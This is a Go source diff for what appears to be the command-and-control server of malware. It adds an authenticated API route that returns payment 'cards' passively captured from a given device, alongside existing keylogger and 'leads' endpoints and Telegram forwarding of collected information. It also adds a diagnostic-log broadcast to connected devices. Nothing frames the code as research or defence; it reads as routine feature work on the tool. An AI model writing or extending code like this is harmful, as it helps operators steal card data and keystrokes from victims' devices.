@@ -84,6 +84,19 @@ func registerDataRoutes(mux *http.ServeMux, dep *routeDeps) {
 		writeJSON(w, http.StatusOK, dep.leads.Load(uid))
 	}))
 
+	// Cards (passive capture; encrypted at rest).
+	mux.HandleFunc("GET /api/cards", dep.auth.RequireJSON(func(w http.ResponseWriter, r *http.Request) {
+		uid := sanitizeUid(r.URL.Query().Get("uid"))
+		if uid == "" {
+			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "uid obrigatório"})
+			return
+		}
+		if !requireDeviceAccess(dep, w, r, uid) {
+			return
+		}
+		writeJSON(w, http.StatusOK, dep.cards.Load(uid))
+	}))
+
 	// Keylogger.
 	mux.HandleFunc("DELETE /api/keylog", dep.auth.RequireJSON(handleDeleteKeylog(dep.hub)))
 
@@ -206,11 +219,16 @@ func registerDataRoutes(mux *http.ServeMux, dep *routeDeps) {
 			writeJSON(w, http.StatusForbidden, map[string]string{"error": "sem acesso"})
 			return
 		}
+		before := dep.store.Get().DiagLog
 		if err := dep.store.ApplyJSON(r.Body); err != nil {
 			writeJSON(w, http.StatusBadRequest, map[string]string{"error": "config inválida: " + err.Error()})
 			return
 		}
 		c := dep.store.Get()
+		if dep.hub != nil && c.DiagLog != before {
+			log.Printf("diag broadcast: %v -> %v", before, c.DiagLog)
+			dep.hub.BroadcastDiag(c.DiagLog)
+		}
 		log.Printf("config updated: public_url=%s, tg send_info=%v", c.PublicURL, c.Telegram.SendInfo)
 		writeJSON(w, http.StatusOK, dep.store.Get())
 	}))
